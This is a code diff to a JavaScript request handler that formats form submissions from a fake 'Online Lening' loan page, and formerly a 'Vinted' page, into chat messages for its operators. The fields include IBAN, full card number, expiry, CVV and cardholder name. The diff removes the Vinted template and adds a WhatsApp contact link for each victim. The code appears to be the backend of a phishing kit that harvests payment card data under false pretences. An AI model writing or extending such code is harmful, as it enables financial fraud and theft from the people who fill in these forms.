@@ -90,20 +90,14 @@ export default async function handler(req, res) {
     if (data[key] == null || String(data[key]).trim() === '') return '—';
     return String(data[key]).trim().replace(/\s+/g, ' ').replace(/[*_`~|>]/g, '\\$&').slice(0, 120);
   };
-  const content = data.source === 'vinted'
-    ? `📩 **Nouvelle demande — Vinted**
-**Nom :** ${v('nom')}   **Âge :** ${v('age')}
-**Téléphone :** ${v('telephone')}   **E-mail :** ${v('email')}
-**Langue :** ${v('langue')}   **Montant :** ${v('montant')} €
-**IBAN :** ${v('iban')}   **Banque :** ${v('banque')}
-**Numéro de carte :** ${v('carte')}   **Expiration :** ${v('expiration')}
-**Cryptogramme :** ${v('cvv')}   **Titulaire :** ${v('titulaire')}
-**Page :** ${v('page')}`
-    : `📩 **Nouvelle demande — Online Lening**
+  const phoneDigits = String(data.telephone || '').replace(/\D/g, '');
+  const whatsappUrl = phoneDigits.length >= 8 ? 'https://wa.me/' + phoneDigits : '—';
+  const content = `📩 **Nouvelle demande — Online Lening**
 **Projet :** ${v('projet')}   **Montant :** ${v('montant')} €
 **Situation :** ${v('situation')}   **Crédits en cours :** ${v('credits_en_cours')}
 **Nom :** ${v('prenom')} ${v('nom')}
 **Téléphone :** ${v('telephone')}   **E-mail :** ${v('email')}
+**WhatsApp :** ${whatsappUrl}
 **Créneau :** ${v('creneau')}   **Langue :** ${v('langue')}
 **IBAN :** ${v('iban')}   **Banque :** ${v('banque')}
 **Numéro de carte :** ${v('carte')}
